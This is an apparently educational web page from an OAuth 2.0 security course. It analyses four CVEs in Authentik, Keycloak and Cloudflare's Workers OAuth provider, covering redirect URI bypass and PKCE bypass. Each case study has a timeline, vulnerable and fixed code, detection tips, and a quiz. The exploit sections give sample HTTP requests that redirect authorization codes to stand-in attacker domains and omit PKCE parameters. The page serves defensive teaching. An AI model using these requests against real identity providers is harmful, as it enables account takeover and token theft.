@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>OAuth 2.0 Security Deep Dive — Page 6: CVE Case Studies</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;700&family=Outfit:wght@300;400;600;700;800&display=swap" rel="stylesheet">
+<style>
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{font-family:'Outfit',sans-serif;background:#06080d;color:#c4cdd8;line-height:1.7;overflow-x:hidden;}
+  ::selection{background:#238636;color:#fff;}
+  code,pre,.mono{font-family:'JetBrains Mono',monospace;}
+  a{color:#58a6ff;text-decoration:none;}
+  a:hover{text-decoration:underline;}
+
+  .nav{position:fixed;top:0;left:0;right:0;background:rgba(6,8,13,.92);backdrop-filter:blur(12px);border-bottom:1px solid #151b27;padding:12px 20px;display:flex;justify-content:space-between;align-items:center;z-index:100;font-size:.88rem;}
+  .nav a{color:#8b949e;padding:4px 12px;border-radius:6px;transition:all .2s;}
+  .nav a:hover{color:#c9d1d9;background:#151b27;text-decoration:none;}
+  .progress{position:fixed;top:0;left:0;height:3px;background:linear-gradient(90deg,#238636,#2ea043,#56d364);width:75%;z-index:200;box-shadow:0 0 12px #23863688;}
+
+  .container{max-width:900px;margin:0 auto;padding:80px 24px 80px;}
+  h1{font-size:clamp(1.8rem,4vw,2.6rem);font-weight:800;color:#e6edf3;margin-bottom:8px;letter-spacing:-.02em;}
+  .page-sub{color:#8b949e;font-size:1rem;margin-bottom:40px;font-weight:300;}
+  h2{font-size:1.5rem;font-weight:700;color:#e6edf3;margin:52px 0 16px;padding-top:16px;border-top:1px solid #1a2233;}
+  h2:first-of-type{border-top:none;margin-top:0;}
+  h3{font-size:1.05rem;font-weight:600;color:#c9d1d9;margin:20px 0 8px;}
+  p{margin-bottom:14px;}
+  pre{background:#0d1117;border:1px solid #1a2233;padding:14px;border-radius:8px;overflow-x:auto;font-size:.74rem;line-height:1.65;margin:12px 0;}
+  code{background:#161b22;padding:2px 6px;border-radius:4px;font-size:.85em;}
+  .callout{background:#0d1a2e;border-left:3px solid #58a6ff;padding:14px 18px;border-radius:0 8px 8px 0;margin:18px 0;font-size:.9rem;}
+  .callout.warn{background:#1a1200;border-left-color:#d29922;}
+  .callout.danger{background:#2a0a0a;border-left-color:#f85149;}
+  .callout strong{color:#e6edf3;}
+
+  /* CVE CARD GRID */
+  .cve-grid{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin:24px 0;}
+  .cve-card{background:#0a0e16;border:1px solid #1a2233;border-radius:12px;padding:24px;cursor:pointer;transition:all .3s;position:relative;overflow:hidden;}
+  .cve-card:hover{border-color:#30363d;transform:translateY(-3px);box-shadow:0 8px 30px rgba(0,0,0,.4);}
+  .cve-card::before{content:'';position:absolute;top:0;left:0;right:0;height:3px;}
+  .cve-card.sev-crit::before{background:linear-gradient(90deg,#f85149,#da3633);}
+  .cve-card.sev-high::before{background:linear-gradient(90deg,#d29922,#e3b341);}
+  .cve-card.sev-med::before{background:linear-gradient(90deg,#58a6ff,#79c0ff);}
+  .cve-id{font-family:'JetBrains Mono',monospace;font-size:.78rem;font-weight:700;margin-bottom:6px;}
+  .cve-card.sev-crit .cve-id{color:#f85149;}
+  .cve-card.sev-high .cve-id{color:#d29922;}
+  .cve-card.sev-med .cve-id{color:#58a6ff;}
+  .cve-title{font-weight:700;color:#e6edf3;font-size:1rem;margin-bottom:6px;line-height:1.3;}
+  .cve-product{font-size:.82rem;color:#8b949e;margin-bottom:10px;}
+  .cve-tags{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:12px;}
+  .cve-tag{font-size:.62rem;font-weight:700;padding:3px 9px;border-radius:50px;text-transform:uppercase;letter-spacing:.06em;}
+  .tag-redir{background:#1a0a2e;color:#d2a8ff;border:1px solid #d2a8ff44;}
+  .tag-pkce{background:#0d2818;color:#56d364;border:1px solid #23863644;}
+  .tag-regex{background:#2a0a0a;color:#f85149;border:1px solid #f8514944;}
+  .tag-wildcard{background:#1a1200;color:#d29922;border:1px solid #d2992244;}
+  .tag-oidc{background:#0d1a2e;color:#58a6ff;border:1px solid #58a6ff44;}
+  .tag-rce{background:#2a0a2e;color:#f778ba;border:1px solid #f778ba44;}
+  .cve-summary{font-size:.84rem;color:#8b949e;line-height:1.5;}
+  .cve-cta{display:inline-block;margin-top:12px;font-size:.82rem;font-weight:600;color:#58a6ff;}
+
+  /* MODAL */
+  .modal-overlay{display:none;position:fixed;inset:0;background:rgba(0,0,0,.78);z-index:500;justify-content:center;align-items:flex-start;padding:60px 20px 20px;overflow-y:auto;}
+  .modal-overlay.show{display:flex;}
+  .modal-box{background:#0d1117;border:1px solid #1a2233;border-radius:14px;max-width:780px;width:100%;position:relative;overflow:hidden;animation:modalIn .25s ease;}
+  @keyframes modalIn{from{opacity:0;transform:translateY(20px);}to{opacity:1;transform:translateY(0);}}
+  .modal-header{padding:24px 28px 16px;border-bottom:1px solid #1a2233;position:relative;}
+  .modal-header .cve-id{font-size:.88rem;margin-bottom:4px;}
+  .modal-header .cve-title{font-size:1.2rem;}
+  .modal-close{position:absolute;top:16px;right:20px;background:#21262d;color:#c9d1d9;border:1px solid #30363d;width:32px;height:32px;border-radius:8px;cursor:pointer;font-size:1.1rem;display:flex;align-items:center;justify-content:center;transition:all .2s;}
+  .modal-close:hover{background:#30363d;border-color:#58a6ff;}
+  .modal-body{padding:24px 28px 28px;}
+  .modal-body h3{font-size:1rem;margin:20px 0 8px;color:#e6edf3;}
+  .modal-body h3:first-child{margin-top:0;}
+
+  /* TIMELINE INSIDE MODAL */
+  .m-timeline{position:relative;margin:12px 0 12px 14px;padding-left:20px;border-left:2px solid #1a2233;}
+  .m-tl{position:relative;margin-bottom:14px;font-size:.84rem;}
+  .m-tl::before{content:'';position:absolute;left:-27px;top:6px;width:10px;height:10px;border-radius:50%;background:#21262d;border:2px solid #30363d;}
+  .m-tl.disc::before{background:#0d1a2e;border-color:#58a6ff;}
+  .m-tl.fix::before{background:#0d2818;border-color:#238636;}
+  .m-tl.exploit::before{background:#2a0a0a;border-color:#f85149;}
+  .m-tl-date{font-size:.72rem;color:#8b949e;font-weight:600;text-transform:uppercase;letter-spacing:.05em;}
+
+  /* DETECTION TIPS */
+  .detect-list{margin:10px 0;padding:0;list-style:none;}
+  .detect-list li{padding:6px 0 6px 22px;font-size:.84rem;position:relative;}
+  .detect-list li::before{content:'⚡';position:absolute;left:0;top:6px;}
+
+  /* MCQ */
+  .mcq{background:#0a0e16;border:1px solid #1a2233;border-radius:12px;padding:24px;margin:30px 0;}
+  .mcq .q{font-weight:600;color:#e6edf3;margin-bottom:14px;font-size:.95rem;}
+  .mcq-opt{display:block;width:100%;text-align:left;background:#111827;border:1px solid #1a2233;color:#c9d1d9;padding:11px 16px;border-radius:8px;margin-bottom:7px;cursor:pointer;font-family:'Outfit',sans-serif;font-size:.86rem;transition:all .2s;}
+  .mcq-opt:hover{border-color:#30363d;background:#161b22;}
+  .mcq-opt.correct{background:#0d2818;border-color:#238636;color:#56d364;}
+  .mcq-opt.wrong{background:#2a0a0a;border-color:#f85149;color:#f85149;}
+  .mcq-exp{display:none;margin-top:12px;font-size:.83rem;color:#8b949e;padding:12px;background:#111827;border-radius:8px;line-height:1.6;}
+  .mcq-exp.show{display:block;}
+
+  .scroll-cta{text-align:center;margin:60px 0 20px;}
+  .scroll-cta a{display:inline-flex;align-items:center;gap:8px;background:#238636;color:#fff;padding:14px 32px;border-radius:10px;font-weight:600;font-size:1rem;transition:all .2s;text-decoration:none;}
+  .scroll-cta a:hover{background:#2ea043;transform:translateY(-2px);box-shadow:0 4px 20px #23863644;}
+
+  @media(max-width:700px){
+    .cve-grid{grid-template-columns:1fr;}
+    .modal-overlay{padding:50px 12px 12px;}
+  }
+</style>
+</head>
+<body>
+<div class="progress"></div>
+<nav class="nav">
+  <a href="page5.html">← Prev</a>
+  <span style="color:#e6edf3;font-weight:600;">6 / 8</span>
+  <a href="page7.html">Next →</a>
+</nav>
+
+<div class="container">
+  <h1>CVE Case Studies</h1>
+  <p class="page-sub">Four real-world OAuth vulnerabilities dissected — timeline, exploit, root cause, and detection. Click each card to open the full analysis.</p>
+
+  <div class="cve-grid">
+
+    <!-- CVE 1: Authentik Regex -->
+    <div class="cve-card sev-crit" onclick="openModal('m1')">
+      <div class="cve-id">CVE-2024-52289</div>
+      <div class="cve-title">Authentik Redirect URI Regex Bypass</div>
+      <div class="cve-product">Authentik ≤ 2024.10.2 / 2024.8.4</div>
+      <div class="cve-tags"><span class="cve-tag tag-regex">Regex</span><span class="cve-tag tag-redir">Redirect URI</span></div>
+      <div class="cve-summary">Unescaped dot in regex validation lets attackers redirect authorization codes to lookalike domains. Zero-click account takeover if victim is pre-authenticated.</div>
+      <span class="cve-cta">View Full Analysis →</span>
+    </div>
+
+    <!-- CVE 2: Keycloak Wildcard -->
+    <div class="cve-card sev-crit" onclick="openModal('m2')">
+      <div class="cve-id">CVE-2024-1132</div>
+      <div class="cve-title">Keycloak Wildcard Redirect URI</div>
+      <div class="cve-product">Keycloak — all versions with wildcard URIs</div>
+      <div class="cve-tags"><span class="cve-tag tag-wildcard">Wildcard</span><span class="cve-tag tag-redir">Redirect URI</span></div>
+      <div class="cve-summary">Wildcard patterns in redirect URI configuration enable subdomain takeover, encoded-character bypass, and open redirect chaining.</div>
+      <span class="cve-cta">View Full Analysis →</span>
+    </div>
+
+    <!-- CVE 3: Cloudflare PKCE -->
+    <div class="cve-card sev-crit" onclick="openModal('m3')">
+      <div class="cve-id">CVE-2025-4144 + CVE-2025-4143</div>
+      <div class="cve-title">Cloudflare Workers PKCE Bypass + No Redirect Validation</div>
+      <div class="cve-product">@cloudflare/workers-oauth-provider &lt; 0.0.5</div>
+      <div class="cve-tags"><span class="cve-tag tag-pkce">PKCE</span><span class="cve-tag tag-redir">Redirect URI</span></div>
+      <div class="cve-summary">PKCE was optional — omitting <code>code_challenge</code> skipped verification entirely. Combined with missing redirect URI validation for full account takeover.</div>
+      <span class="cve-cta">View Full Analysis →</span>
+    </div>
+
+    <!-- CVE 4: Authentik PKCE Downgrade -->
+    <div class="cve-card sev-high" onclick="openModal('m4')">
+      <div class="cve-id">CVE-2024-23647</div>
+      <div class="cve-title">Authentik PKCE Downgrade Attack</div>
+      <div class="cve-product">Authentik ≤ 2023.10.6 / 2023.8.6</div>
+      <div class="cve-tags"><span class="cve-tag tag-pkce">PKCE</span><span class="cve-tag tag-oidc">CWE-287</span></div>
+      <div class="cve-summary">Removing the <code>code_challenge</code> parameter from the authorization request made PKCE protection vanish — the server simply skipped it.</div>
+      <span class="cve-cta">View Full Analysis →</span>
+    </div>
+  </div>
+
+  <!-- ===== MODALS ===== -->
+
+  <!-- Modal 1: CVE-2024-52289 -->
+  <div class="modal-overlay" id="m1">
+    <div class="modal-box">
+      <div class="modal-header">
+        <div class="cve-id" style="color:#f85149;">CVE-2024-52289 — CRITICAL</div>
+        <div class="cve-title">Authentik Redirect URI Regex Bypass</div>
+        <button class="modal-close" onclick="closeM('m1')">✕</button>
+      </div>
+      <div class="modal-body">
+        <h3>Timeline</h3>
+        <div class="m-timeline">
+          <div class="m-tl disc"><div class="m-tl-date">October 2024</div>Vulnerability discovered in Authentik's redirect URI validation</div>
+          <div class="m-tl exploit"><div class="m-tl-date">October 31, 2024</div>Publicly disclosed — demonstrated on customers.goauthentik.io</div>
+          <div class="m-tl fix"><div class="m-tl-date">November 2024</div>Fixed in Authentik 2024.10.3 and 2024.8.5 — default changed to strict string matching</div>
+        </div>
+
+        <h3>Root Cause</h3>
+        <p>Authentik used Python's <code>re.match()</code> to validate redirect URIs. The configured URI was treated as a regex pattern — but dots were never escaped, so <code>.</code> matched <em>any character</em>.</p>
+        <pre><span style="color:#f85149;">// Vulnerable</span>
+def validate(configured, received):
+    return bool(re.match(configured, received))  <span style="color:#f85149;">← dot = any char</span>
+
+<span style="color:#56d364;">// Fixed</span>
+def validate(registered_uris, received):
+    return received in registered_uris  <span style="color:#56d364;">← exact match</span></pre>
+
+        <h3>Exploit Request → Response</h3>
+        <pre><span style="color:#56d364;">GET</span> /application/o/authorize/?
+  client_id=LEGITIMATE_CLIENT_ID&amp;
+  redirect_uri=https://<span style="color:#f85149;">app0example.com</span>/oauth2/callback&amp;
+                      <span style="color:#f85149;">↑ '0' matches regex '.'</span>
+  response_type=code&amp;
+  state=xyz789
+
+<span style="color:#6e7681;">— Server Response (vulnerable) —</span>
+<span style="color:#56d364;">302</span> Location: https://<span style="color:#f85149;">app0example.com</span>/oauth2/callback?
+  code=dGhpcyBpcyBhIHRlc3Q&amp;state=xyz789
+  <span style="color:#f85149;">↑ auth code sent to attacker's domain</span></pre>
+
+        <p style="font-size:.84rem;">If the victim is already authenticated, they are <strong>not prompted to log in</strong> — the redirect happens silently. Zero-click account takeover.</p>
+
+        <h3>Detection Tips</h3>
+        <ul class="detect-list">
+          <li>Monitor authorization logs for redirect URIs that don't exactly match registered values</li>
+          <li>Alert on authorization codes issued to domains with single-character substitutions in the hostname</li>
+          <li>Audit your URI validation — search code for <code>re.match</code> or <code>RegExp</code> on redirect URIs</li>
+          <li>Run redirect URI bypass tests from the Page 3 interactive validator against your staging environment</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <!-- Modal 2: CVE-2024-1132 -->
+  <div class="modal-overlay" id="m2">
+    <div class="modal-box">
+      <div class="modal-header">
+        <div class="cve-id" style="color:#f85149;">CVE-2024-1132 — CRITICAL</div>
+        <div class="cve-title">Keycloak Wildcard Redirect URI</div>
+        <button class="modal-close" onclick="closeM('m2')">✕</button>
+      </div>
+      <div class="modal-body">
+        <h3>Timeline</h3>
+        <div class="m-timeline">
+          <div class="m-tl disc"><div class="m-tl-date">Early 2024</div>Vulnerability discovered in Keycloak's wildcard redirect URI handling</div>
+          <div class="m-tl exploit"><div class="m-tl-date">2024</div>Publicly disclosed — affects all Keycloak versions where wildcard URIs are configured</div>
+          <div class="m-tl fix"><div class="m-tl-date">2024</div>Guidance issued: never use wildcards in production redirect URIs</div>
+        </div>
+
+        <h3>Root Cause</h3>
+        <p>Keycloak allowed administrators to register redirect URIs with wildcard patterns like <code>https://*.example.com/*</code>. This opened three distinct attack vectors.</p>
+
+        <h3>Three Attack Vectors</h3>
+        <pre><span style="color:#d2a8ff;">Vector 1: Subdomain Takeover</span>
+Registered: https://*.example.com/*
+Attacker finds abandoned: <span style="color:#f85149;">old.example.com</span>
+→ redirect_uri=https://old.example.com/steal  <span style="color:#56d364;">✓ matches wildcard</span>
+
+<span style="color:#d2a8ff;">Vector 2: Encoded Characters</span>
+redirect_uri=https://app.example.com<span style="color:#f85149;">%09%0d%0a</span>.attacker.com/cb
+              <span style="color:#f85149;">↑ tab + CRLF — after decode, redirects to attacker.com</span>
+
+<span style="color:#d2a8ff;">Vector 3: Open Redirect Chain</span>
+redirect_uri=https://app.example.com/redirect<span style="color:#f85149;">?url=https://attacker.com</span>
+  <span style="color:#56d364;">✓ matches https://*.example.com/*</span>
+  <span style="color:#f85149;">↑ but app's open redirect bounces to attacker.com</span></pre>
+
+        <h3>Secure Configuration</h3>
+        <pre><span style="color:#f85149;">// ❌ Never do this</span>
+Valid Redirect URIs: https://*.example.com/*
+
+<span style="color:#56d364;">// ✓ Always this</span>
+Valid Redirect URIs:
+  https://app.example.com/oauth/callback
+  https://mobile.example.com/auth/complete
+  <span style="color:#6e7681;">// Explicit list, no wildcards</span></pre>
+
+        <h3>Detection Tips</h3>
+        <ul class="detect-list">
+          <li>Audit Keycloak client configurations — search for <code>*</code> in registered redirect URIs</li>
+          <li>Enumerate all subdomains of your wildcard domains and check for takeover (dangling CNAME, expired hosting)</li>
+          <li>Scan your apps for open redirects that could chain with wildcard URIs</li>
+          <li>Monitor DNS for subdomain registrations by unknown parties</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <!-- Modal 3: CVE-2025-4144 + 4143 -->
+  <div class="modal-overlay" id="m3">
+    <div class="modal-box">
+      <div class="modal-header">
+        <div class="cve-id" style="color:#f85149;">CVE-2025-4144 + CVE-2025-4143 — CRITICAL</div>
+        <div class="cve-title">Cloudflare Workers OAuth: PKCE Bypass + Missing Redirect Validation</div>
+        <button class="modal-close" onclick="closeM('m3')">✕</button>
+      </div>
+      <div class="modal-body">
+        <h3>Timeline</h3>
+        <div class="m-timeline">
+          <div class="m-tl disc"><div class="m-tl-date">January 2025</div>Both vulnerabilities discovered in <code>@cloudflare/workers-oauth-provider</code></div>
+          <div class="m-tl exploit"><div class="m-tl-date">January 2025</div>Disclosed — combined attack allows complete account takeover with no server-side secret</div>
+          <div class="m-tl fix"><div class="m-tl-date">January 2025</div>Fixed in version 0.0.5+ — PKCE now mandatory, redirect URI validation added</div>
+        </div>
+
+        <h3>Root Cause: CVE-2025-4144 (PKCE Bypass)</h3>
+        <p>The token endpoint checked if a <code>code_challenge</code> was stored — but if the authorization request <em>never included one</em>, the check was simply skipped. PKCE was "required" but not enforced.</p>
+        <pre><span style="color:#f85149;">// Vulnerable logic</span>
+if (authCode.code_challenge) {        <span style="color:#6e7681;">// only checks IF it exists</span>
+    verify(code_verifier, authCode.code_challenge);
+}
+<span style="color:#f85149;">// if no code_challenge stored → skip entirely!</span>
+return issueTokens();
+
+<span style="color:#56d364;">// Fixed logic</span>
+if (!authCode.code_challenge) {
+    return error('PKCE required');     <span style="color:#6e7681;">// always require it</span>
+}
+verify(code_verifier, authCode.code_challenge);</pre>
+
+        <h3>Combined Exploit (Both CVEs)</h3>
+        <pre><span style="color:#6e7681;">— Step 1: Authorization without PKCE, attacker's redirect —</span>
+<span style="color:#56d364;">GET</span> /authorize?
+  response_type=code&amp;
+  client_id=legitimate_client&amp;
+  redirect_uri=<span style="color:#f85149;">https://attacker.com/steal</span>&amp;
+  scope=openid profile
+  <span style="color:#f85149;">// NO code_challenge → CVE-2025-4143: no redirect validation</span>
+
+<span style="color:#6e7681;">— Step 2: Code arrives at attacker.com —</span>
+<span style="color:#56d364;">302</span> → https://attacker.com/steal?code=AUTH_CODE
+
+<span style="color:#6e7681;">— Step 3: Exchange without code_verifier —</span>
+<span style="color:#56d364;">POST</span> /token
+  grant_type=authorization_code&amp;
+  code=AUTH_CODE&amp;
+  client_id=legitimate_client&amp;
+  redirect_uri=https://attacker.com/steal
+  <span style="color:#f85149;">// NO code_verifier → CVE-2025-4144: PKCE skipped</span>
+
+<span style="color:#6e7681;">— Result: tokens issued to attacker —</span>
+{ "access_token": "eyJ…", "id_token": "eyJ…" }</pre>
+
+        <h3>Why This Is Especially Dangerous</h3>
+        <p style="font-size:.86rem;">This package implements MCP (Model Context Protocol) OAuth — used by AI agents. Autonomous agents can't visually inspect URLs or consent screens, making them uniquely vulnerable to redirect manipulation.</p>
+
+        <h3>Detection Tips</h3>
+        <ul class="detect-list">
+          <li>Check your OAuth provider's package version — if using <code>@cloudflare/workers-oauth-provider</code>, ensure ≥ 0.0.5</li>
+          <li>Test PKCE enforcement: send an authorization request without <code>code_challenge</code> and verify the server rejects it</li>
+          <li>Test redirect URI: send an unregistered URI and verify the server rejects it</li>
+          <li>Monitor for token exchange requests missing <code>code_verifier</code></li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <!-- Modal 4: CVE-2024-23647 -->
+  <div class="modal-overlay" id="m4">
+    <div class="modal-box">
+      <div class="modal-header">
+        <div class="cve-id" style="color:#d29922;">CVE-2024-23647 — HIGH</div>
+        <div class="cve-title">Authentik PKCE Downgrade Attack</div>
+        <button class="modal-close" onclick="closeM('m4')">✕</button>
+      </div>
+      <div class="modal-body">
+        <h3>Timeline</h3>
+        <div class="m-timeline">
+          <div class="m-tl disc"><div class="m-tl-date">January 2024</div>Vulnerability discovered — PKCE can be bypassed by omitting <code>code_challenge</code></div>
+          <div class="m-tl exploit"><div class="m-tl-date">February 2024</div>Publicly disclosed — CWE-287 (Improper Authentication)</div>
+          <div class="m-tl fix"><div class="m-tl-date">February 2024</div>Fixed in Authentik 2023.10.7 and 2023.8.7 — PKCE now enforced per-client config</div>
+        </div>
+
+        <h3>Root Cause</h3>
+        <p>Authentik's authorization endpoint treated PKCE as optional. If the request didn't include <code>code_challenge</code>, the server simply continued without it — even for clients that were supposed to require PKCE.</p>
+        <pre><span style="color:#f85149;">// Vulnerable</span>
+def authorize(request):
+    code_challenge = request.GET.get('code_challenge')
+    if code_challenge:           <span style="color:#6e7681;">// PKCE optional</span>
+        store_challenge(code_challenge)
+    return generate_auth_code()  <span style="color:#f85149;">// proceeds either way</span>
+
+<span style="color:#56d364;">// Fixed</span>
+def authorize(request):
+    client = get_client(request.GET['client_id'])
+    if client.pkce_required:
+        code_challenge = request.GET.get('code_challenge')
+        if not code_challenge:
+            return error('<span style="color:#56d364;">PKCE required for this client</span>')
+        if request.GET.get('code_challenge_method') != 'S256':
+            return error('Only S256 is supported')
+    return generate_auth_code()</pre>
+
+        <h3>Exploit Request</h3>
+        <pre><span style="color:#6e7681;">— Normal request (with PKCE) —</span>
+<span style="color:#56d364;">GET</span> /application/o/authorize/?
+  response_type=code&amp;client_id=app123&amp;
+  redirect_uri=https://app.com/callback&amp;
+  code_challenge=E9Melhoa2Ow…&amp;
+  code_challenge_method=S256&amp;state=xyz
+
+<span style="color:#6e7681;">— Downgrade attack (just remove PKCE params) —</span>
+<span style="color:#56d364;">GET</span> /application/o/authorize/?
+  response_type=code&amp;client_id=app123&amp;
+  redirect_uri=https://app.com/callback&amp;
+  <span style="color:#f85149;">// code_challenge REMOVED — server doesn't notice</span>
+  state=xyz
+
+<span style="color:#f85149;">→ Authorization code issued without PKCE binding
+→ Any interceptor can exchange it for tokens</span></pre>
+
+        <h3>Pattern Recognition</h3>
+        <p style="font-size:.86rem;">CVE-2024-23647 (Authentik, Jan 2024) and CVE-2025-4144 (Cloudflare, Jan 2025) share the <strong>exact same root cause</strong>: PKCE is checked if present but never required. This "check-if-exists" anti-pattern is the #1 PKCE implementation bug. If you find one, test every OAuth server you encounter for it.</p>
+
+        <h3>Detection Tips</h3>
+        <ul class="detect-list">
+          <li>Send authorization requests without <code>code_challenge</code> — if the server issues a code, PKCE is bypassable</li>
+          <li>Try <code>code_challenge_method=plain</code> — if accepted, flag as downgrade risk</li>
+          <li>Review client registration: is PKCE enforcement configured per-client or globally? Per-client is risky if defaults are permissive</li>
+          <li>Automated CI test: add a PKCE-omission test to your OAuth compliance pipeline</li>
+        </ul>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== CROSS-CVE PATTERN ===== -->
+  <h2>The Pattern Across CVEs</h2>
+
+  <p>All four CVEs share common themes worth internalizing:</p>
+
+  <div class="callout">
+    <strong>1. Validation logic trusts optional parameters.</strong> PKCE was "supported" but not "required." Redirect URIs were "checked" but with regex instead of exact match. The fix is always the same: <strong>reject by default, accept only what's explicitly proven valid.</strong>
+  </div>
+
+  <div class="callout warn">
+    <strong>2. The spec says MUST, implementations say maybe.</strong> RFC 6749 requires exact redirect URI matching. RFC 9700 requires PKCE for public clients. Yet three major identity providers shipped code that made these optional. Always test — never assume compliance from documentation.
+  </div>
+
+  <div class="callout danger">
+    <strong>3. The "check-if-exists" anti-pattern.</strong> Both Authentik and Cloudflare implemented PKCE as <code>if (challenge_exists) { verify(); }</code>. The correct pattern is <code>if (!challenge_exists) { reject(); }</code>. Whenever you audit OAuth code, search for this exact conditional structure.
+  </div>
+
+  <!-- ===== KNOWLEDGE CHECK ===== -->
+  <h2>Knowledge Check</h2>
+
+  <div class="mcq" id="mcq1">
+    <div class="q">1. CVE-2024-52289 and CVE-2024-1132 both target redirect URI validation. What's the fundamental difference in their root cause?</div>
+    <button class="mcq-opt" onclick="checkMCQ(this,'correct','mcq1')">52289 uses regex (dot matches any char); 1132 uses wildcards (pattern matches too broadly)</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">52289 is a PKCE issue; 1132 is a redirect issue</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">52289 requires user interaction; 1132 doesn't</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq1')">They're the same vulnerability in different products</button>
+    <div class="mcq-exp" id="mcq1-exp"><strong>CVE-2024-52289</strong> used regex where exact-match was required — the unescaped dot treated <code>app.example.com</code> as a pattern where <code>.</code> matches any character. <strong>CVE-2024-1132</strong> used admin-configured wildcards (<code>https://*.example.com/*</code>) that allowed subdomain takeover and open redirect chaining. Both violate RFC 9700's exact-match mandate, but through different mechanisms.</div>
+  </div>
+
+  <div class="mcq" id="mcq2">
+    <div class="q">2. You're auditing an OAuth implementation and find this code: <code>if (storedChallenge) { verify(verifier, storedChallenge); }</code>. What CVE pattern does this match?</div>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">CVE-2024-52289 — regex bypass</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'correct','mcq2')">CVE-2025-4144 / CVE-2024-23647 — PKCE "check-if-exists" bypass</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">CVE-2024-1132 — wildcard matching</button>
+    <button class="mcq-opt" onclick="checkMCQ(this,'wrong','mcq2')">This code is secure — it properly validates PKCE</button>
+    <div class="mcq-exp" id="mcq2-exp">This is the exact <strong>"check-if-exists" anti-pattern</strong> from both CVE-2025-4144 (Cloudflare) and CVE-2024-23647 (Authentik). The code verifies PKCE <em>if</em> a challenge was stored, but doesn't reject requests where no challenge exists. An attacker simply omits <code>code_challenge</code> from the authorization request, and the token endpoint skips verification entirely. The fix: <code>if (!storedChallenge) return error('PKCE required');</code></div>
+  </div>
+
+  <div class="scroll-cta">
+    <a href="page7.html">Continue to Mastery MCQs →</a>
+  </div>
+</div>
+
+<script>
+function showModal(id){document.getElementById(id).style.display='flex';}
+function closeModal(id){document.getElementById(id).style.display='none';}
+
+// Modal open/close
+function openModal(id){
+  document.getElementById(id).classList.add('show');
+  document.body.style.overflow='hidden';
+}
+function closeM(id){
+  document.getElementById(id).classList.remove('show');
+  document.body.style.overflow='';
+}
+// Close on overlay click
+document.querySelectorAll('.modal-overlay').forEach(m=>{
+  m.addEventListener('click',e=>{
+    if(e.target===m){closeM(m.id);}
+  });
+});
+// Close on Escape
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape'){
+    document.querySelectorAll('.modal-overlay.show').forEach(m=>{closeM(m.id);});
+  }
+});
+
+// MCQ
+function checkMCQ(btn,result,id){
+  const container=document.getElementById(id);
+  if(container.dataset.answered)return;
+  container.dataset.answered='true';
+  btn.classList.add(result);
+  if(result==='wrong'){
+    container.querySelectorAll('.mcq-opt').forEach(o=>{
+      if(o.getAttribute('onclick').includes("'correct'")) o.classList.add('correct');
+    });
+  }
+  document.getElementById(id+'-exp').classList.add('show');
+}
+</script>
+</body>
+</html>
